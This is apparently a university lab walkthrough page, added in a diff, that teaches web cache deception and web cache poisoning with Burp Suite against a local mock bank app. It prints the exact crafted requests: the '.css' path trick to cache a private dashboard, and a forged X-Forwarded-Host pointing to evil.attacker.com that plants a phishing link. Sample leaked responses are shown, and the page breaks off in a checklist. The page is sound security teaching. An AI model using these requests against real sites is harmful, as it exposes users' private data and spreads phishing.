@@ -1,0 +1,731 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Burp Suite Walkthrough — Web Cache Lab</title>
+  <style>
+    :root {
+      --bg:       #0f1117;
+      --surface:  #1a1d2e;
+      --surface2: #242840;
+      --border:   #2e3250;
+      --text:     #e2e8f0;
+      --dim:      #718096;
+      --victim:   #4299e1;
+      --attacker: #e53e3e;
+      --success:  #48bb78;
+      --warning:  #f6ad55;
+      --danger:   #fc8181;
+      --green:    #68d391;
+      --cyan:     #76e4f7;
+      --yellow:   #f6e05e;
+      --purple:   #b794f4;
+    }
+
+    *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+    body { font-family: 'Segoe UI', system-ui, sans-serif; background: var(--bg); color: var(--text); line-height: 1.6; }
+
+    /* ── Header ── */
+    header {
+      background: var(--surface);
+      border-bottom: 1px solid var(--border);
+      padding: 1rem 2rem;
+      display: flex; align-items: center; justify-content: space-between; flex-wrap: wrap; gap: 0.75rem;
+      position: sticky; top: 0; z-index: 100;
+    }
+    header h1 { font-size: 1.2rem; color: #fff; }
+    header h1 span { color: var(--attacker); }
+    .nav-link {
+      border: 1px solid var(--border); color: var(--dim); padding: 0.3rem 0.8rem;
+      border-radius: 4px; font-size: 0.82rem; text-decoration: none; transition: all 0.2s;
+    }
+    .nav-link:hover { border-color: var(--victim); color: var(--victim); }
+
+    /* ── Layout ── */
+    .content { max-width: 980px; margin: 0 auto; padding: 2rem; }
+    .section { margin-bottom: 3rem; }
+
+    .section-title {
+      font-size: 1.05rem; font-weight: 700; color: #fff;
+      padding-bottom: 0.65rem; border-bottom: 1px solid var(--border);
+      margin-bottom: 1.1rem;
+      display: flex; align-items: center; gap: 0.6rem;
+    }
+    .tag {
+      font-size: 0.68rem; font-weight: 800; padding: 0.15rem 0.55rem;
+      border-radius: 3px; text-transform: uppercase; letter-spacing: 0.06em;
+    }
+    .t-setup    { background: rgba(183,148,244,.15); color: var(--purple);   border: 1px solid var(--purple); }
+    .t-wcd      { background: rgba(66,153,225,.12);  color: var(--victim);   border: 1px solid var(--victim); }
+    .t-wcp      { background: rgba(229,62,62,.12);   color: var(--attacker); border: 1px solid var(--attacker); }
+    .t-checklist{ background: rgba(72,187,120,.12);  color: var(--success);  border: 1px solid var(--success); }
+
+    /* ── Step card ── */
+    .step { background: var(--surface); border: 1px solid var(--border); border-radius: 8px; margin-bottom: 1rem; overflow: hidden; }
+    .step-hdr {
+      background: var(--surface2); padding: 0.75rem 1.2rem;
+      border-bottom: 1px solid var(--border);
+      display: flex; align-items: center; gap: 0.7rem;
+    }
+    .snum {
+      width: 26px; height: 26px; border-radius: 50%; flex-shrink: 0;
+      display: flex; align-items: center; justify-content: center;
+      font-size: 0.72rem; font-weight: 800;
+    }
+    .s-setup    { background: rgba(183,148,244,.2); color: var(--purple);   border: 1px solid var(--purple); }
+    .s-victim   { background: rgba(66,153,225,.15); color: var(--victim);   border: 1px solid var(--victim); }
+    .s-attacker { background: rgba(229,62,62,.15);  color: var(--attacker); border: 1px solid var(--attacker); }
+    .step-title { font-weight: 600; font-size: 0.9rem; }
+    .step-body  { padding: 1rem 1.2rem; }
+    p { font-size: 0.87rem; margin-bottom: 0.6rem; }
+    p:last-child { margin-bottom: 0; }
+
+    /* ── HTTP blocks ── */
+    .blabel { font-size: 0.68rem; text-transform: uppercase; letter-spacing: 0.07em; color: var(--dim); margin: 0.65rem 0 0.2rem; }
+    .http-block {
+      background: #070a11; border: 1px solid var(--border); border-radius: 6px;
+      padding: 0.75rem 1rem; font-family: 'Consolas', monospace; font-size: 0.78rem;
+      line-height: 1.85; overflow-x: auto; margin-bottom: 0.65rem;
+    }
+    .rl   { color: var(--yellow); font-weight: 700; }
+    .hn   { color: var(--cyan); }
+    .hv   { color: var(--text); }
+    .hh   { color: var(--warning); }  /* highlight header */
+    .ha   { color: var(--danger); font-weight: 700; }  /* attack header */
+    .hit  { color: var(--danger); font-weight: 700; }
+    .miss { color: var(--warning); }
+    .ok   { color: var(--success); font-weight: 700; }
+    .dim  { color: var(--dim); }
+    .del  { color: var(--dim); text-decoration: line-through; }
+    .bl   { color: var(--dim); }      /* body line */
+    .bh   { color: var(--danger); background: rgba(229,62,62,.18); border-radius: 2px; padding: 0 2px; } /* body highlight */
+    .cmt  { color: #3d4f6b; font-style: italic; }
+    hr.s  { border: none; border-top: 1px solid var(--border); margin: 0.45rem 0; }
+
+    /* ── Callouts ── */
+    .callout {
+      border-radius: 6px; padding: 0.7rem 0.95rem; margin: 0.65rem 0;
+      font-size: 0.84rem; line-height: 1.5;
+      display: flex; gap: 0.65rem; align-items: flex-start;
+    }
+    .ci { background: rgba(66,153,225,.1);  border: 1px solid var(--victim);   }
+    .cs { background: rgba(72,187,120,.1);  border: 1px solid var(--success);  }
+    .cw { background: rgba(246,173,85,.1);  border: 1px solid var(--warning);  }
+    .cd { background: rgba(229,62,62,.13);  border: 1px solid var(--attacker); }
+    .callout-icon { font-size: 1rem; flex-shrink: 0; margin-top: 0.05rem; }
+
+    /* ── Grid ── */
+    .col2 { display: grid; grid-template-columns: 1fr 1fr; gap: 0.75rem; margin-top: 0.65rem; }
+    @media (max-width: 680px) { .col2 { grid-template-columns: 1fr; } }
+    .mini {
+      background: var(--surface2); border: 1px solid var(--border);
+      border-radius: 6px; padding: 0.75rem;
+    }
+    .mini h4 { font-size: 0.84rem; margin-bottom: 0.3rem; color: #fff; }
+    .mini p  { font-size: 0.8rem; }
+
+    /* ── Reference table ── */
+    .ref { background: var(--surface); border: 1px solid var(--border); border-radius: 8px; overflow: hidden; }
+    .ref-row { display: flex; align-items: flex-start; gap: 1rem; padding: 0.6rem 1.2rem; border-bottom: 1px solid var(--border); font-size: 0.84rem; }
+    .ref-row:last-child { border-bottom: none; }
+    .ref-key { color: var(--dim); min-width: 180px; font-size: 0.78rem; flex-shrink: 0; }
+    .ref-val { font-family: 'Consolas', monospace; font-size: 0.8rem; color: var(--text); }
+    .rv-ok  { color: var(--success); }
+    .rv-bad { color: var(--danger); }
+
+    /* ── Checklist ── */
+    .chk { list-style: none; background: var(--surface); border: 1px solid var(--border); border-radius: 8px; overflow: hidden; }
+    .chk li { display: flex; gap: 0.75rem; padding: 0.65rem 1.2rem; border-bottom: 1px solid var(--border); font-size: 0.87rem; align-items: flex-start; }
+    .chk li:last-child { border-bottom: none; }
+    .box { width: 18px; height: 18px; border: 1.5px solid var(--border); border-radius: 4px; flex-shrink: 0; margin-top: 0.15rem; }
+
+    code { font-family: 'Consolas', monospace; color: var(--warning); background: var(--surface2); padding: 0.05rem 0.3rem; border-radius: 3px; font-size: 0.85em; }
+    kbd  { background: var(--surface2); border: 1px solid var(--border); border-radius: 3px; padding: 0.05rem 0.35rem; font-family: 'Consolas', monospace; font-size: 0.8rem; }
+    strong { font-weight: 600; color: #fff; }
+    a { color: var(--victim); }
+    a:hover { text-decoration: underline; }
+    ul { padding-left: 1.2rem; font-size: 0.87rem; }
+    ul li { margin-bottom: 0.3rem; }
+
+    /* ── Mitigation styles ── */
+    .t-fix { background: rgba(72,187,120,.12); color: var(--success); border: 1px solid var(--success); }
+    .diff-rm  { display:block; color:var(--danger);  background:rgba(229,62,62,.1);  border-left:3px solid var(--danger);  padding:0.05rem 0.5rem; }
+    .diff-add { display:block; color:var(--success); background:rgba(72,187,120,.1); border-left:3px solid var(--success); padding:0.05rem 0.5rem; }
+    .diff-ctx { display:block; color:var(--dim); padding:0.05rem 0.5rem; }
+  </style>
+</head>
+<body>
+
+<header>
+  <div>
+    <h1>Web Cache Lab — <span>Burp Suite Walkthrough</span></h1>
+    <div style="font-size:0.75rem;color:var(--dim);margin-top:0.2rem">
+      MITS 6100G — Step-by-step demonstration via Proxy + Repeater
+    </div>
+  </div>
+  <a href="/demo.html" class="nav-link">← Live Demo</a>
+</header>
+
+<div class="content">
+
+<!-- ═══════════════════════════════════════════════════════════════════════
+     SECTION 0 — SETUP
+════════════════════════════════════════════════════════════════════════ -->
+<div class="section">
+  <div class="section-title"><span class="tag t-setup">Setup</span> Configure Burp Suite</div>
+
+  <div class="callout cw">
+    <span class="callout-icon">⚠</span>
+    <div>Burp Suite's default proxy listener is <strong>port 8080</strong> — the same as this lab.
+    You must change one of them before you can proxy traffic. The simplest fix is to move Burp to <strong>port 8082</strong>.</div>
+  </div>
+
+  <div class="step">
+    <div class="step-hdr"><div class="snum s-setup">1</div><div class="step-title">Move Burp's proxy listener to port 8082</div></div>
+    <div class="step-body">
+      <p>Open Burp Suite → <strong>Proxy</strong> tab → <strong>Proxy settings</strong> (or the gear icon) → under <em>Proxy listeners</em>, click the existing <code>127.0.0.1:8080</code> entry → <strong>Edit</strong> → change port to <code>8082</code> → OK.</p>
+      <div class="callout ci">
+        <span class="callout-icon">ℹ</span>
+        <div><strong>Alternative:</strong> keep Burp on 8080 and change the lab. In <code>docker-compose.yml</code>, change <code>"8080:80"</code> to <code>"8888:80"</code>, then run <code>docker compose up --build -d</code>. Use <code>http://localhost:8888</code> for the lab URL in all steps below.</div>
+      </div>
+    </div>
+  </div>
+
+  <div class="step">
+    <div class="step-hdr"><div class="snum s-setup">2</div><div class="step-title">Set your browser to proxy through Burp</div></div>
+    <div class="step-body">
+      <p><strong>Easiest option — Burp's built-in browser:</strong> Proxy tab → <em>Open browser</em>. It's pre-configured, no proxy settings or CA cert needed. Use this for the demo.</p>
+      <div class="col2">
+        <div class="mini">
+          <h4>Firefox (manual)</h4>
+          <p>Settings → Network Settings → Manual proxy configuration:<br>
+          HTTP Proxy: <code>127.0.0.1</code>&nbsp; Port: <code>8082</code><br>
+          Check <em>"Also use this proxy for HTTPS"</em></p>
+        </div>
+        <div class="mini">
+          <h4>Chrome / Edge (manual)</h4>
+          <p>Install <strong>FoxyProxy</strong> extension → add proxy <code>127.0.0.1:8082</code>.<br>
+          Or launch Chrome with:<br>
+          <code style="font-size:0.75em">--proxy-server=127.0.0.1:8082</code></p>
+        </div>
+      </div>
+      <p style="margin-top:0.75rem">You also need to install the Burp CA certificate so HTTPS sites work. With the built-in browser this is done automatically.</p>
+    </div>
+  </div>
+
+  <div class="step">
+    <div class="step-hdr"><div class="snum s-setup">3</div><div class="step-title">Verify everything is working</div></div>
+    <div class="step-body">
+      <p>In the proxied browser, visit <a href="http://localhost:8080/" target="_blank">http://localhost:8080/</a>. The SecurePortal Bank login page should appear, and a <code>GET / HTTP/1.1</code> entry should appear in Burp's <strong>Proxy → HTTP history</strong>.</p>
+      <p>If history is empty, check: proxy listener port, browser proxy settings, and that Intercept is <strong>Off</strong> (green toggle in the Proxy tab).</p>
+    </div>
+  </div>
+</div>
+
+
+<!-- ═══════════════════════════════════════════════════════════════════════
+     SECTION 1 — WEB CACHE DECEPTION
+════════════════════════════════════════════════════════════════════════ -->
+<div class="section">
+  <div class="section-title"><span class="tag t-wcd">Attack 1</span> Web Cache Deception — Burp Repeater Walkthrough</div>
+
+  <p style="font-size:0.85rem;color:var(--dim);margin-bottom:1.1rem">
+    Goal: make Nginx cache ruchi's private dashboard under a static-looking URL, then retrieve that cached copy with no authentication at all.
+  </p>
+
+  <!-- 1.1 Login -->
+  <div class="step">
+    <div class="step-hdr"><div class="snum s-victim">1</div><div class="step-title">Log in as victim — capture the session cookie</div></div>
+    <div class="step-body">
+      <p>Make sure Intercept is <strong>Off</strong>. In the proxied browser visit <code>http://localhost:8080/</code>, enter <code>ruchi</code> / <code>password123</code>, click Login.</p>
+      <p>In <strong>Proxy → HTTP history</strong> you will see three entries: <code>POST /login</code> → <code>302</code> → <code>GET /dashboard</code>. Find the <code>GET /dashboard</code> row, right-click → <strong>Send to Repeater</strong>.</p>
+
+      <div class="blabel">What POST /login response looks like (note the cookie)</div>
+      <div class="http-block">
+        <div class="ok">HTTP/1.1 302 Found</div>
+        <div><span class="hh hn">Set-Cookie</span>: <span class="hh hv">connect.sid=s%3A<span class="bh">YOUR_SID_VALUE</span>; Path=/; HttpOnly; SameSite=Lax</span></div>
+        <div><span class="hn">Location</span>: <span class="hv">/dashboard</span></div>
+        <div class="cmt">  ↑ This cookie is what gives the victim their authenticated session.
+  ↑ The attacker never needs to steal it — that's what makes WCD different from hijacking.</div>
+      </div>
+
+      <div class="callout ci">
+        <span class="callout-icon">ℹ</span>
+        <div>The <code>connect.sid</code> cookie value is automatically included in the <code>GET /dashboard</code> request that Repeater received. You do not need to copy it manually.</div>
+      </div>
+    </div>
+  </div>
+
+  <!-- 1.2 Baseline -->
+  <div class="step">
+    <div class="step-hdr"><div class="snum s-victim">2</div><div class="step-title">Repeater — baseline: normal dashboard (no caching)</div></div>
+    <div class="step-body">
+      <p>In Repeater, rename the tab <strong>"Baseline"</strong>. Send the request exactly as received.</p>
+
+      <div class="blabel">Request</div>
+      <div class="http-block">
+        <div class="rl">GET /dashboard HTTP/1.1</div>
+        <div><span class="hn">Host</span>: <span class="hv">localhost:8080</span></div>
+        <div><span class="hh hn">Cookie</span>: <span class="hh hv">connect.sid=s%3A…</span></div>
+      </div>
+
+      <div class="blabel">Response — what to look for</div>
+      <div class="http-block">
+        <div class="ok">HTTP/1.1 200 OK</div>
+        <div><span class="hh hn">Cache-Control</span>: <span class="hh hv">private, no-store</span></div>
+        <div class="cmt">  ↑ Backend correctly says "do not cache this."</div>
+        <div class="cmt">  ↑ No X-Cache-Status header — Nginx passed through without caching (default location block).</div>
+      </div>
+
+      <div class="callout cs">
+        <span class="callout-icon">✓</span>
+        <div><strong>Screenshot this for your report.</strong> The absence of <code>X-Cache-Status</code> proves Nginx does not cache <code>/dashboard</code> accessed directly — the vulnerability only triggers when the URL has a static-file extension.</div>
+      </div>
+    </div>
+  </div>
+
+  <!-- 1.3 Prime cache -->
+  <div class="step">
+    <div class="step-hdr"><div class="snum s-victim">3</div><div class="step-title">Repeater — send the crafted URL with your session cookie (MISS)</div></div>
+    <div class="step-body">
+
+      <div class="callout cw">
+        <span class="callout-icon">⚠</span>
+        <div><strong>Burp 2026 note:</strong> "Duplicate tab" can be unreliable in some builds. The most reliable method is to go back to <strong>Proxy → HTTP history</strong> and send the dashboard request to Repeater a second time. That creates a fresh tab you can edit independently.</div>
+      </div>
+
+      <!-- sub-step A -->
+      <p style="margin-top:0.6rem"><strong>3-A &nbsp;Get the authenticated request into a NEW Repeater tab</strong></p>
+      <div class="col2" style="margin-top:0.4rem">
+        <div class="mini">
+          <h4>Method 1 — from HTTP history (recommended)</h4>
+          <p>Go to <strong>Proxy → HTTP history</strong>.<br>
+          Find the <code>GET /dashboard</code> row (it has a <code>200</code> response and your cookie in the request).<br>
+          Right-click that row → <strong>Send to Repeater</strong>.<br>
+          Switch to the <strong>Repeater</strong> tab — a new numbered tab appears alongside "Baseline".</p>
+        </div>
+        <div class="mini">
+          <h4>Method 2 — duplicate in Repeater</h4>
+          <p>In Repeater, <strong>right-click the "Baseline" tab label</strong> (the small text at the top, not the panel) → look for <strong>Duplicate tab</strong> or <strong>Clone tab</strong>.<br>
+          If you see neither option, use Method 1 instead.</p>
+        </div>
+      </div>
+
+      <!-- sub-step B -->
+      <p style="margin-top:0.9rem"><strong>3-B &nbsp;Switch to Raw view so you can edit the request</strong></p>
+      <p>In the new Repeater tab, look at the top of the <em>Request</em> panel (left side). You will see view tabs:</p>
+      <div class="http-block" style="font-size:0.82rem;line-height:2">
+        <span style="background:var(--surface);border:1px solid var(--border);padding:0.1rem 0.6rem;border-radius:4px;margin-right:0.3rem;color:var(--dim)">Pretty</span>
+        <span style="background:var(--victim);border:1px solid var(--victim);padding:0.1rem 0.6rem;border-radius:4px;margin-right:0.3rem;color:#fff;font-weight:700">Raw</span>  ← click this
+        <span style="background:var(--surface);border:1px solid var(--border);padding:0.1rem 0.6rem;border-radius:4px;color:var(--dim)">Hex</span>
+      </div>
+      <p>Click <strong>Raw</strong>. You will now see the full HTTP request as plain text that you can click and type in.</p>
+
+      <!-- sub-step C -->
+      <p style="margin-top:0.9rem"><strong>3-C &nbsp;Edit the URL — change <code>/dashboard</code> to <code>/dashboard/account-report.css</code></strong></p>
+      <p>The first line of the request currently reads:</p>
+      <div class="http-block">
+        <div class="rl">GET /dashboard HTTP/1.1</div>
+      </div>
+      <p>Click your mouse cursor <strong>directly after</strong> the word <code>dashboard</code> on that line (between <code>dashboard</code> and the space before <code>HTTP</code>). Type <code>/account-report.css</code>. The line must now read exactly:</p>
+      <div class="http-block">
+        <div class="rl">GET /dashboard/account-report.css HTTP/1.1</div>
+        <div><span class="hn">Host</span>: <span class="hv">localhost:8080</span></div>
+        <div><span class="hh hn">Cookie</span>: <span class="hh hv">connect.sid=s%3A…  ← must still be here</span></div>
+      </div>
+      <p>Do <strong>not</strong> touch the Cookie line — keep it exactly as it is.</p>
+
+      <!-- sub-step D -->
+      <p style="margin-top:0.9rem"><strong>3-D &nbsp;Check the Repeater target and click Send</strong></p>
+      <p>At the very top of the Repeater pane you will see a target bar showing something like <code>https://localhost:8080</code> or <code>http://localhost:8080</code>. It must say <code>localhost</code> and <code>8080</code>. If it shows a different host, click the pencil icon and correct it.</p>
+      <p>Now click the orange <strong>Send</strong> button.</p>
+
+      <div class="blabel">Expected response — look in the Response panel (right side)</div>
+      <div class="http-block">
+        <div class="ok">HTTP/1.1 200 OK</div>
+        <div><span class="hh hn">Cache-Control</span>: <span class="hh hv">private, no-store</span></div>
+        <div class="cmt">  ↑ Backend still says "do not cache" — it behaves correctly.</div>
+        <div><span class="miss hn">X-Cache-Status</span>: <span class="miss hv">MISS</span></div>
+        <div class="cmt">  ↑ Nginx matched the .css extension, ignored Cache-Control, and cached the response.</div>
+        <hr class="s">
+        <div class="bl">&lt;h2&gt;Welcome, ruchi!&lt;/h2&gt;</div>
+        <div class="bl">&lt;p&gt;Account Number: <span class="bh">1234-5678-9012-3456</span>&lt;/p&gt;</div>
+        <div class="bl">&lt;p&gt;SSN (partial): <span class="bh">***-**-6789</span>&lt;/p&gt;</div>
+      </div>
+
+      <div class="callout cw">
+        <span class="callout-icon">⚡</span>
+        <div>MISS means Nginx just wrote ruchi's private page into its cache under the URL <code>/dashboard/account-report.css</code>. Anyone who requests that URL — with or without a cookie — will now receive this response from cache.</div>
+      </div>
+
+      <!-- troubleshooting -->
+      <p style="margin-top:0.9rem"><strong>If you do NOT see X-Cache-Status: MISS — troubleshooting checklist</strong></p>
+      <div style="background:var(--surface2);border:1px solid var(--border);border-radius:6px;padding:0.75rem 1rem;font-size:0.83rem">
+        <div style="margin-bottom:0.4rem">☐ &nbsp;Request line is exactly <code>GET /dashboard/account-report.css HTTP/1.1</code> — no extra spaces or typos.</div>
+        <div style="margin-bottom:0.4rem">☐ &nbsp;Repeater target shows <code>localhost</code> port <code>8080</code> (not 8082 or any other port).</div>
+        <div style="margin-bottom:0.4rem">☐ &nbsp;Cookie header is still present in the request.</div>
+        <div style="margin-bottom:0.4rem">☐ &nbsp;You are in <strong>Raw</strong> view — in Pretty view edits sometimes do not apply correctly.</div>
+        <div style="margin-bottom:0.4rem">☐ &nbsp;Docker containers are running: open a terminal and run <code>docker compose ps</code> — both <code>backend</code> and <code>nginx</code> should say <em>running</em>.</div>
+        <div>☐ &nbsp;If you see a 404, re-check the URL has no double slashes. If you see HTML with no X-Cache-Status at all, Nginx may not be processing it — confirm you are hitting port 8080 (Nginx), not 3000 (Express directly).</div>
+      </div>
+
+    </div>
+  </div>
+
+  <!-- 1.4 Attacker -->
+  <div class="step">
+    <div class="step-hdr"><div class="snum s-attacker">4</div><div class="step-title">Repeater — attacker steals cached data with NO cookie (HIT)</div></div>
+    <div class="step-body">
+
+      <p><strong>4-A &nbsp;Open another new Repeater tab</strong></p>
+      <p>Go back to <strong>Proxy → HTTP history</strong>. Find the same <code>GET /dashboard</code> row. Right-click → <strong>Send to Repeater</strong> again. A second new tab appears in Repeater.</p>
+
+      <p style="margin-top:0.75rem"><strong>4-B &nbsp;Switch to Raw view and change the URL (same as step 3-B/3-C)</strong></p>
+      <p>Click <strong>Raw</strong>. Change <code>GET /dashboard HTTP/1.1</code> → <code>GET /dashboard/account-report.css HTTP/1.1</code>.</p>
+
+      <p style="margin-top:0.75rem"><strong>4-C &nbsp;Delete the Cookie header line entirely</strong></p>
+      <p>In Raw view, find the line that starts with <code>Cookie:</code>. Click at the very beginning of that line, then hold <kbd>Shift</kbd> and press <kbd>End</kbd> to select the whole line, then press <kbd>Delete</kbd> or <kbd>Backspace</kbd>. Also delete the empty line left behind if any. The request must contain <strong>no Cookie header at all</strong>.</p>
+
+      <div class="blabel">Request — what it must look like before you click Send</div>
+      <div class="http-block">
+        <div class="rl">GET /dashboard/account-report.css HTTP/1.1</div>
+        <div><span class="hn">Host</span>: <span class="hv">localhost:8080</span></div>
+        <div><span class="hn">User-Agent</span>: <span class="hv">…</span></div>
+        <div><span class="hn">Accept</span>: <span class="hv">…</span></div>
+        <div class="del">Cookie: connect.sid=s%3A…   ← this line must be gone</div>
+        <div class="cmt">  ↑ No authentication whatsoever. Pure anonymous request.</div>
+      </div>
+
+      <p>Click <strong>Send</strong>.</p>
+
+      <div class="blabel">Response — proof of data leak</div>
+      <div class="http-block">
+        <div class="ok">HTTP/1.1 200 OK</div>
+        <div><span class="hit hn">X-Cache-Status</span>: <span class="hit hv">HIT   ← Nginx served from cache, never asked the backend</span></div>
+        <div><span class="hn">Date</span>: <span class="hv">Mon, 13 Jul 2026 18:00:08 GMT   ← current time (Nginx updates this each serve)</span></div>
+        <div><span class="hit hn">X-Cached-At</span>: <span class="hit hv">Mon, 13 Jul 2026 18:00:00 GMT   ← frozen generation time (8 sec older = cache age)</span></div>
+        <div><span class="hh hn">Cache-Control</span>: <span class="hh hv">private, no-store   ← backend's instruction that was ignored</span></div>
+        <hr class="s">
+        <div class="bl">&lt;h2&gt;Welcome, ruchi!&lt;/h2&gt;</div>
+        <div class="bl">&lt;p&gt;Account Number: <span class="bh">1234-5678-9012-3456</span>&lt;/p&gt;</div>
+        <div class="bl">&lt;p&gt;Balance: <span class="bh">$42,000.00</span>&lt;/p&gt;</div>
+        <div class="bl">&lt;p&gt;SSN (partial): <span class="bh">***-**-6789</span>&lt;/p&gt;</div>
+        <div class="bl">&lt;p&gt;Email: <span class="bh">ruchi@secureportalbank.com</span>&lt;/p&gt;</div>
+        <div class="bl">&lt;p&gt;Phone: <span class="bh">+1 (613) 555-0187</span>&lt;/p&gt;</div>
+      </div>
+
+      <div class="callout cd">
+        <span class="callout-icon">⚠</span>
+        <div>
+          <strong>Attack confirmed.</strong> Zero cookies, zero login — full private account data returned from Nginx cache.<br><br>
+          <strong>For your video/report</strong>, show Step 3 tab and Step 4 tab side by side:
+          <ul style="margin-top:0.4rem">
+            <li>Step 3 tab: Cookie present → <code>X-Cache-Status: MISS</code>, <code>Date</code> ≈ <code>X-Cached-At</code> (both fresh)</li>
+            <li>Step 4 tab: no Cookie → <code>X-Cache-Status: HIT</code>, <code>Date</code> is <strong>newer</strong> than <code>X-Cached-At</code> (gap = age)</li>
+          </ul>
+        </div>
+      </div>
+
+      <div class="callout ci" style="margin-top:0.5rem">
+        <span class="callout-icon">ℹ</span>
+        <div><strong>Why X-Cached-At proves the cache age:</strong> The backend stamps every response with <code>X-Cached-At = current time</code>. Nginx freezes this inside its cache entry. On each HIT, Nginx updates <code>Date</code> to the current time but leaves <code>X-Cached-At</code> unchanged. <code>Date − X-Cached-At</code> = exact seconds the response has been in cache.</div>
+      </div>
+    </div>
+  </div>
+</div>
+
+
+<!-- ═══════════════════════════════════════════════════════════════════════
+     SECTION 2 — WEB CACHE POISONING
+════════════════════════════════════════════════════════════════════════ -->
+<div class="section">
+  <div class="section-title"><span class="tag t-wcp">Attack 2</span> Web Cache Poisoning — Burp Repeater Walkthrough</div>
+
+  <p style="font-size:0.85rem;color:var(--dim);margin-bottom:1.1rem">
+    Goal: inject a malicious value into the cached copy of a <em>public</em> page so that every subsequent visitor receives the poisoned version — no authentication required on either side.
+  </p>
+
+  <!-- 2.1 Poison -->
+  <div class="step">
+    <div class="step-hdr"><div class="snum s-attacker">1</div><div class="step-title">Repeater — attacker poisons the /support cache entry</div></div>
+    <div class="step-body">
+      <p>In Repeater, open a new tab (<kbd>Ctrl+T</kbd>). Rename it <strong>"WCP – Poison"</strong>. Set the target host to <code>localhost</code> port <code>8080</code> (click the pencil icon next to the target in the top-right of the Repeater pane).</p>
+      <p>Paste or type the following request:</p>
+
+      <div class="blabel">Request — attacker forges X-Forwarded-Host</div>
+      <div class="http-block">
+        <div class="rl">GET /support HTTP/1.1</div>
+        <div><span class="hn">Host</span>: <span class="hv">localhost:8080</span></div>
+        <div><span class="ha hn">X-Forwarded-Host</span>: <span class="ha hv">evil.attacker.com</span></div>
+        <div class="cmt">  ↑ The backend reflects this header into the HTML response.</div>
+        <div><span class="ha hn">Pragma</span>: <span class="ha hv">no-cache</span></div>
+        <div class="cmt">  ↑ Forces Nginx to bypass any existing cached entry and fetch fresh from the backend.
+  ↑ The new (poisoned) response is then stored, replacing whatever was there before.</div>
+      </div>
+
+      <div class="blabel">Response</div>
+      <div class="http-block">
+        <div class="ok">HTTP/1.1 200 OK</div>
+        <div><span class="miss hn">X-Cache-Status</span>: <span class="miss hv">BYPASS</span></div>
+        <div class="cmt">  ↑ BYPASS = Pragma: no-cache triggered cache bypass. The new response IS stored.</div>
+        <div><span class="hn">X-Cached-At</span>: <span class="hv">Mon, 13 Jul 2026 18:05:00 GMT   ← frozen in cache at this time</span></div>
+        <hr class="s">
+        <div class="bl">…&lt;a href="http://<span class="bh">evil.attacker.com</span>/reset-password"&gt;password reset page&lt;/a&gt;…</div>
+        <div class="cmt">  ↑ The attacker's domain is now embedded in the page and cached by Nginx.</div>
+      </div>
+
+      <div class="callout cw">
+        <span class="callout-icon">⚡</span>
+        <div>The cache key for <code>/support</code> is <code>$scheme$proxy_host$uri</code> — it does <strong>not</strong> include <code>X-Forwarded-Host</code>. So the poisoned response is stored under the same key that every normal visitor uses. All subsequent requests to <code>/support</code> (regardless of their headers) will now receive this cached poisoned page.</div>
+      </div>
+    </div>
+  </div>
+
+  <!-- 2.2 Victim -->
+  <div class="step">
+    <div class="step-hdr"><div class="snum s-victim">2</div><div class="step-title">Repeater — victim receives poisoned page (no special headers)</div></div>
+    <div class="step-body">
+      <p>Duplicate the "WCP – Poison" tab. Rename it <strong>"WCP – Victim"</strong>.</p>
+      <p><strong>Delete both</strong> the <code>X-Forwarded-Host</code> line and the <code>Pragma</code> line. This simulates any ordinary user visiting the support page.</p>
+
+      <div class="blabel">Request — completely normal visitor</div>
+      <div class="http-block">
+        <div class="rl">GET /support HTTP/1.1</div>
+        <div><span class="hn">Host</span>: <span class="hv">localhost:8080</span></div>
+        <div class="del">X-Forwarded-Host: evil.attacker.com   ← DELETED</div>
+        <div class="del">Pragma: no-cache                      ← DELETED</div>
+        <div class="cmt">  ↑ Nothing unusual. Standard request any browser would make.</div>
+      </div>
+
+      <div class="blabel">Response — poisoned page served from cache</div>
+      <div class="http-block">
+        <div class="ok">HTTP/1.1 200 OK</div>
+        <div><span class="hit hn">X-Cache-Status</span>: <span class="hit hv">HIT   ← served from cache, backend was never contacted</span></div>
+        <div><span class="hn">Date</span>: <span class="hv">Mon, 13 Jul 2026 18:05:06 GMT   ← current time (updated by Nginx)</span></div>
+        <div><span class="hit hn">X-Cached-At</span>: <span class="hit hv">Mon, 13 Jul 2026 18:05:00 GMT   ← frozen at poison time (6 sec gap = age)</span></div>
+        <hr class="s">
+        <div class="bl">…&lt;a href="http://<span class="bh">evil.attacker.com</span>/reset-password"&gt;password reset page&lt;/a&gt;…</div>
+        <div class="cmt">  ↑ Victim clicks this → submits credentials to attacker-controlled site (phishing).</div>
+        <div class="bl">&lt;p&gt;Serving request via host: <span class="bh">evil.attacker.com</span>&lt;/p&gt;</div>
+      </div>
+
+      <div class="callout cd">
+        <span class="callout-icon">⚠</span>
+        <div>
+          <strong>Poisoning confirmed.</strong> The victim sent no special headers yet received the malicious version of the page. Any user clicking the password-reset link would be redirected to a phishing site.<br><br>
+          Side-by-side view for report / video:
+          <ul style="margin-top:0.4rem">
+            <li>Left tab "WCP – Poison": forged header → <code>BYPASS</code>, <code>evil.attacker.com</code> in body</li>
+            <li>Right tab "WCP – Victim": no special headers → <code>HIT</code>, same poisoned body</li>
+          </ul>
+        </div>
+      </div>
+    </div>
+  </div>
+</div>
+
+
+<!-- ═══════════════════════════════════════════════════════════════════════
+     SECTION 3 — SCREENSHOT CHECKLIST
+════════════════════════════════════════════════════════════════════════ -->
+<div class="section">
+  <div class="section-title"><span class="tag t-checklist">Checklist</span> Screenshots / Video Evidence</div>
+
+  <ul class="chk">
+    <li><div class="box"></div><div><strong>WCD-1 — Baseline:</strong> Repeater "Baseline" tab. Request: <code>GET /dashboard</code> with Cookie. Response: <code>Cache-Control: private, no-store</code>, no <code>X-Cache-Status</code> header. Proves normal access is not cached.</div></li>
+    <li><div class="box"></div><div><strong>WCD-2 — Prime (MISS):</strong> Repeater "WCD – Prime" tab. Request: <code>GET /dashboard/account-report.css</code> with Cookie. Response: <code>X-Cache-Status: MISS</code> + private account HTML in body. Proves Nginx cached the private page.</div></li>
+    <li><div class="box"></div><div><strong>WCD-3 — Attacker (HIT) ★ key proof:</strong> Repeater "WCD – Attacker" tab. Request: same URL, <em>no Cookie header</em>. Response: <code>X-Cache-Status: HIT</code>, <code>X-Cached-At</code> older than <code>Date</code> (gap = cache age), full private data in body. Screenshot request and response side-by-side.</div></li>
